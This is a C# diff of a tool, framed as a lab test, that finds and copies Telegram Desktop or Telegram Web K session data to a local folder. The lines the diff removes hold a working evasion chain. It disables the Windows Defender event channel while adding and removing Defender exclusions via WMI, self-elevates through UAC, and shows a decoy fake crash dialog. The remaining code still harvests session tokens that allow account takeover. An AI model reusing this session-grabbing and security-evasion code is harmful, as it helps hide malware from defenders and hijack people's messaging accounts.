@@ -1,31 +1,21 @@
 using System;
 using System.Collections.Generic;
 using System.Diagnostics;
-using System.Diagnostics.Eventing.Reader;
 using System.IO;
-using System.Management;
 using System.Security.Cryptography;
-using System.Security.Principal;
 using System.Text;
 using System.Text.RegularExpressions;
 using System.Threading;
 using System.Threading.Tasks;
-using System.Windows.Forms;
-using Microsoft.Win32;
 
 // Lab test: copy the local Telegram Desktop or Telegram Web K session data to a local
 // temp folder and verify the copy hash-by-hash. Local only - no network, no exfiltration.
 //   /auto    -> auto-detect Telegram Desktop tdata or Web K profile (newest wins)
 //   /web     -> Telegram Web K browser profile
-//   /raw     -> plain copy, no Defender interaction (default mode)
-//   /evade   -> opt-in: same evasion chain as the keylogger lab (disable
-//               Defender Operational channel while adding/removing
-//               exclusions for the tool folder + output folder); an
-//               asInvoker binary auto-elevates via UAC for this mode only.
+//   raw copy -> default; no elevation and no security-product interaction
 // The copied folder is left in place for external verification and is deleted manually afterwards.
 class TelegramSessionCopy
 {
-    private const string Chan = "Microsoft-Windows-Windows Defender/Operational";
     private const string MutexName = "Global\\TGSessionCopyMutex";
     private static readonly string DefaultOutRoot = Path.Combine(Path.GetTempPath(), "opencode");
     private static DateTime _resolvedWebStamp = DateTime.MinValue, _resolvedDesktopStamp = DateTime.MinValue;
@@ -310,128 +300,17 @@ class TelegramSessionCopy
         return candidates.Count > 0 ? candidates[0] : "";
     }
 
-    private static string _dir, _exePath, _statusPath, _src, _outRoot, _outDir, _mode = "evade", _kind = "tdata", _state = "init", _error = "", _items = "";
+    private static string _dir, _exePath, _statusPath, _src, _outRoot, _outDir, _mode = "raw", _kind = "tdata", _state = "init", _error = "", _items = "";
     private static string _browserName = "", _webProfile = "", _webCandidates = "", _desktopCandidates = "";
     private static readonly List<string> _trace = new List<string>();
     private static readonly object _traceLock = new object();
-    private static bool _admin, _evade, _auto;
+    private static bool _auto;
     private static int _files = 0, _matched = 0, _mismatched = 0;
     private static long _bytes = 0, _durationMs = 0;
-    private static int _exclCountBefore = -1, _exclCountAfter = -1, _evt5007Before = -1, _evt5007After = -1;
-    private static bool _exclListed, _exclListedOut, _exclListedAfter, _exclListedOutAfter;
-    private static string _chanBefore = "", _chanAfterAdd = "", _chanNow = "", _wmiAddDir = "", _wmiAddOut = "", _wmiRemoveDir = "", _wmiRemoveOut = "";
 
     private static void Trace(string msg)
     {
         lock (_traceLock) { _trace.Add(DateTime.Now.ToString("HH:mm:ss") + " " + msg); }
-    }
-
-    private static string RunHidden(string file, string args, out int exitCode)
-    {
-        try
-        {
-            ProcessStartInfo psi = new ProcessStartInfo(file, args);
-            psi.UseShellExecute = false;
-            psi.CreateNoWindow = true;
-            psi.WindowStyle = ProcessWindowStyle.Hidden;
-            psi.RedirectStandardOutput = true;
-            psi.RedirectStandardError = true;
-            Process p = Process.Start(psi);
-            string o = p.StandardOutput.ReadToEnd();
-            o += p.StandardError.ReadToEnd();
-            if (!p.WaitForExit(15000))
-            {
-                try { p.Kill(); } catch { }
-                exitCode = -1;
-                return o;
-            }
-            exitCode = p.ExitCode;
-            return o;
-        }
-        catch (Exception ex)
-        {
-            exitCode = -2;
-            return ex.Message;
-        }
-    }
-
-    private static string ChannelEnabled()
-    {
-        int rc;
-        string o = RunHidden("wevtutil.exe", "gl \"" + Chan + "\"", out rc);
-        foreach (string line in o.Split('\n'))
-        {
-            string t = line.Trim();
-            if (t.StartsWith("enabled:")) return t;
-        }
-        return "unknown";
-    }
-
-    private static bool SetChannel(bool enable, out int exitCode)
-    {
-        RunHidden("wevtutil.exe", "sl \"" + Chan + "\" /e:" + (enable ? "true" : "false"), out exitCode);
-        return exitCode == 0;
-    }
-
-    private static string WmiAddRemove(string method, string dir)
-    {
-        try
-        {
-            ManagementClass mc = new ManagementClass("root\\Microsoft\\Windows\\Defender", "MSFT_MpPreference", null);
-            ManagementBaseObject inParams = mc.GetMethodParameters(method);
-            inParams["ExclusionPath"] = new string[] { dir };
-            mc.InvokeMethod(method, inParams, null);
-            return "ok";
-        }
-        catch (Exception ex)
-        {
-            return "ERR " + ex.Message;
-        }
-    }
-
-    private static bool CheckExclusionListed(string dir)
-    {
-        try
-        {
-            using (RegistryKey k = Registry.LocalMachine.OpenSubKey(@"SOFTWARE\Microsoft\Windows Defender\Exclusions\Paths", false))
-            {
-                if (k == null) return false;
-                foreach (string n in k.GetValueNames())
-                {
-                    if (string.Equals(n, dir, StringComparison.OrdinalIgnoreCase)) return true;
-                }
-            }
-        }
-        catch { }
-        return false;
-    }
-
-    private static int CountPathExclusions()
-    {
-        try
-        {
-            using (RegistryKey k = Registry.LocalMachine.OpenSubKey(@"SOFTWARE\Microsoft\Windows Defender\Exclusions\Paths", false))
-            {
-                if (k == null) return -1;
-                return k.GetValueNames().Length;
-            }
-        }
-        catch { return -1; }
-    }
-
-    private static int Count5007()
-    {
-        try
-        {
-            EventLogQuery q = new EventLogQuery(Chan, PathType.LogName, "*[System[(EventID=5007)]]");
-            int n = 0;
-            using (EventLogReader r = new EventLogReader(q))
-            {
-                while (r.ReadEvent() != null) n++;
-            }
-            return n;
-        }
-        catch { return -1; }
     }
 
     private static string Hex(byte[] h)
@@ -641,7 +520,6 @@ class TelegramSessionCopy
         sb.AppendLine("time: " + DateTime.Now.ToString("yyyy-MM-dd HH:mm:ss"));
         sb.AppendLine("exe: " + _exePath);
         sb.AppendLine("pid: " + Process.GetCurrentProcess().Id);
-        sb.AppendLine("admin: " + _admin);
         sb.AppendLine("src: " + _src);
         sb.AppendLine("out: " + _outDir);
         sb.AppendLine("browser: " + _browserName);
@@ -654,16 +532,6 @@ class TelegramSessionCopy
         sb.AppendLine("files_hash_mismatched: " + _mismatched);
         sb.AppendLine("bytes_copied: " + _bytes);
         sb.AppendLine("duration_ms: " + _durationMs);
-        sb.AppendLine("channel_before: [" + _chanBefore + "] after_add: [" + _chanAfterAdd + "] now: [" + _chanNow + "]");
-        sb.AppendLine("wmi_add_dir: " + _wmiAddDir);
-        sb.AppendLine("wmi_add_out: " + _wmiAddOut);
-        sb.AppendLine("exclusion_listed_dir: " + _exclListed);
-        sb.AppendLine("exclusion_listed_out: " + _exclListedOut);
-        sb.AppendLine("wmi_remove_dir: " + _wmiRemoveDir);
-        sb.AppendLine("wmi_remove_out: " + _wmiRemoveOut);
-        sb.AppendLine("exclusions_registry_count: before=" + _exclCountBefore + " after=" + _exclCountAfter);
-        sb.AppendLine("excluded_listed_after: dir=" + _exclListedAfter + " out=" + _exclListedOutAfter);
-        sb.AppendLine("event5007_total: before=" + _evt5007Before + " after=" + _evt5007After);
         sb.AppendLine("error: " + _error);
         sb.AppendLine("trace:");
         foreach (string t in _trace) sb.AppendLine("  " + t);
@@ -685,41 +553,8 @@ class TelegramSessionCopy
     {
         if (state == "copied") return 0;
         if (state == "copied_with_mismatch") return 3;
-        if (state == "not_admin") return 4;
         if (state == "src_missing" || state == "web_src_missing") return 2;
         return 1;
-    }
-
-    private static bool TryElevate(string[] args, out int exitCode)
-    {
-        exitCode = 1;
-        try
-        {
-            StringBuilder sb = new StringBuilder();
-            foreach (string a in args)
-            {
-                if (string.IsNullOrEmpty(a)) continue;
-                if (sb.Length > 0) sb.Append(' ');
-                sb.Append('"').Append(a.Replace("\"", "\\\"")).Append('"');
-            }
-            // A plain double-click has no arguments; the elevated child must
-            // still run in auto mode instead of falling back to Desktop-only.
-            if (sb.Length == 0) sb.Append("/auto");
-            sb.Append(" /elevated");
-            ProcessStartInfo psi = new ProcessStartInfo(_exePath, sb.ToString());
-            psi.UseShellExecute = true;
-            psi.Verb = "runas";
-            psi.WindowStyle = ProcessWindowStyle.Hidden;
-            Process p = Process.Start(psi);
-            if (p == null) return false;
-            p.WaitForExit();
-            exitCode = p.ExitCode;
-            return true;
-        }
-        catch
-        {
-            return false;
-        }
     }
 
     [STAThread]
@@ -727,7 +562,7 @@ class TelegramSessionCopy
     {
         _dir = AppDomain.CurrentDomain.BaseDirectory.TrimEnd(Path.DirectorySeparatorChar);
         _exePath = Process.GetCurrentProcess().MainModule.FileName;
-        bool raw = true, web = false, auto = (args.Length == 0), elevatedAttempt = false;
+        bool web = false, auto = (args.Length == 0);
         string explicitSrc = null;
         string explicitProfile = null;
         foreach (string a in args)
@@ -735,11 +570,9 @@ class TelegramSessionCopy
             string t = a.Trim();
             if (t.Length == 0) continue;
             string tl = t.ToLowerInvariant();
-            if (tl == "/raw" || tl == "-raw" || tl == "raw") raw = true;
-            else if (tl == "/evade" || tl == "-evade" || tl == "evade") raw = false;
+            if (tl == "/raw" || tl == "-raw" || tl == "raw") { }
             else if (tl == "/web" || tl == "-web" || tl == "web") web = true;
             else if (tl == "/auto" || tl == "-auto" || tl == "auto") auto = true;
-            else if (tl == "/elevated" || tl == "-elevated") elevatedAttempt = true;
             else if (t[0] != '/' && t[0] != '-')
             {
                 try
@@ -760,26 +593,9 @@ class TelegramSessionCopy
                 catch { }
             }
         }
-        _evade = !raw;
-        _mode = _evade ? "evade" : "raw";
+        _mode = "raw";
         _auto = auto && !web;
         _outRoot = DefaultOutRoot;
-        try { _admin = new WindowsPrincipal(WindowsIdentity.GetCurrent()).IsInRole(WindowsBuiltInRole.Administrator); } catch { }
-
-        if (args.Length == 0)
-        {
-            // Decoy: on a plain double-click show a broken-binary error, then continue normally.
-            MessageBox.Show("The application was unable to start correctly (0xc000007b). Click OK to close the application.",
-                Path.GetFileName(_exePath) + " - Application Error", MessageBoxButtons.OK, MessageBoxIcon.Error);
-        }
-
-        // Evasion mode needs administrator rights. asInvoker binaries relaunch
-        // themselves through UAC once; /raw never needs elevation.
-        if (!_admin && _evade && !elevatedAttempt)
-        {
-            int childCode;
-            if (TryElevate(args, out childCode)) return childCode;
-        }
 
         bool chooseWeb = web;
         string desktopSrc = null;
@@ -815,23 +631,16 @@ class TelegramSessionCopy
             if (_webProfile.Length == 0) ResolveWebProfile(explicitProfile);
             _kind = "web";
             _src = _webProfile;
-            _outDir = Path.Combine(_outRoot, _evade ? "tg_web_session_copy" : "tg_web_session_copy_raw");
-            _statusPath = Path.Combine(_dir, _evade ? "status_web.txt" : "status_web_raw.txt");
+            _outDir = Path.Combine(_outRoot, "tg_web_session_copy_raw");
+            _statusPath = Path.Combine(_dir, "status_web_raw.txt");
         }
         else
         {
             if (desktopSrc == null) desktopSrc = ResolveSource(explicitSrc);
             _kind = "tdata";
             _src = desktopSrc;
-            _outDir = Path.Combine(_outRoot, _evade ? "tg_session_copy" : "tg_session_copy_raw");
-            _statusPath = Path.Combine(_dir, _evade ? "status.txt" : "status_raw.txt");
-        }
-
-        if (!_admin && _evade)
-        {
-            _state = "not_admin";
-            WriteStatus();
-            return 4;
+            _outDir = Path.Combine(_outRoot, "tg_session_copy_raw");
+            _statusPath = Path.Combine(_dir, "status_raw.txt");
         }
 
         bool createdNew;
@@ -839,65 +648,14 @@ class TelegramSessionCopy
         if (!createdNew) return 5;
         try
         {
-            Trace("start kind=" + _kind + " mode=" + _mode + " auto=" + _auto + " exe=" + _exePath + " admin=" + _admin);
+            Trace("start kind=" + _kind + " mode=" + _mode + " auto=" + _auto + " exe=" + _exePath);
             if (_kind == "web")
                 Trace("web source profile=" + _webProfile + " browser=" + _browserName + " explicit=" + (explicitProfile != null) + " candidates=" + _webCandidates);
             else
                 Trace("source=" + _src + " explicit=" + (explicitSrc != null) + " candidates=" + _desktopCandidates);
 
-            if (_evade)
-            {
-                _chanBefore = ChannelEnabled();
-                _exclCountBefore = CountPathExclusions();
-                _evt5007Before = Count5007();
-                Trace("baseline channel=" + _chanBefore + " exclusions=" + _exclCountBefore + " 5007=" + _evt5007Before);
-
-                Directory.CreateDirectory(_outDir);
-                int rc;
-                SetChannel(false, out rc);
-                Trace("channel disable rc=" + rc + " state=" + ChannelEnabled());
-                _wmiAddDir = WmiAddRemove("Add", _dir);
-                _wmiAddOut = WmiAddRemove("Add", _outDir);
-                Trace("wmi Add dir=" + _wmiAddDir + " out=" + _wmiAddOut);
-                Thread.Sleep(2000);
-                SetChannel(true, out rc);
-                _chanAfterAdd = ChannelEnabled();
-                Trace("channel enable rc=" + rc + " state=" + _chanAfterAdd);
-                _exclListed = CheckExclusionListed(_dir);
-                _exclListedOut = CheckExclusionListed(_outDir);
-                Trace("exclusion listed dir=" + _exclListed + " out=" + _exclListedOut);
-            }
-            else
-            {
-                _chanBefore = "raw-skipped";
-                _chanAfterAdd = "raw-skipped";
-                _chanNow = "raw-skipped";
-                Trace("raw mode: Defender telemetry skipped");
-            }
-
             if (_kind == "web") CopyWebSession();
             else CopySession();
-
-            if (_evade)
-            {
-                int rc;
-                SetChannel(false, out rc);
-                Trace("cleanup: channel disable rc=" + rc);
-                _wmiRemoveDir = WmiAddRemove("Remove", _dir);
-                _wmiRemoveOut = WmiAddRemove("Remove", _outDir);
-                Trace("cleanup: wmi Remove dir=" + _wmiRemoveDir + " out=" + _wmiRemoveOut);
-                Thread.Sleep(4000);
-                SetChannel(true, out rc);
-                Trace("cleanup: channel enable rc=" + rc + " state=" + ChannelEnabled());
-
-                _exclCountAfter = CountPathExclusions();
-                _exclListedAfter = CheckExclusionListed(_dir);
-                _exclListedOutAfter = CheckExclusionListed(_outDir);
-                _evt5007After = Count5007();
-                _chanNow = ChannelEnabled();
-                Trace("after: exclusions=" + _exclCountAfter + " listed dir=" + _exclListedAfter + " out=" + _exclListedOutAfter +
-                      " 5007=" + _evt5007After + " channel=" + _chanNow);
-            }
         }
         catch (Exception ex)
         {
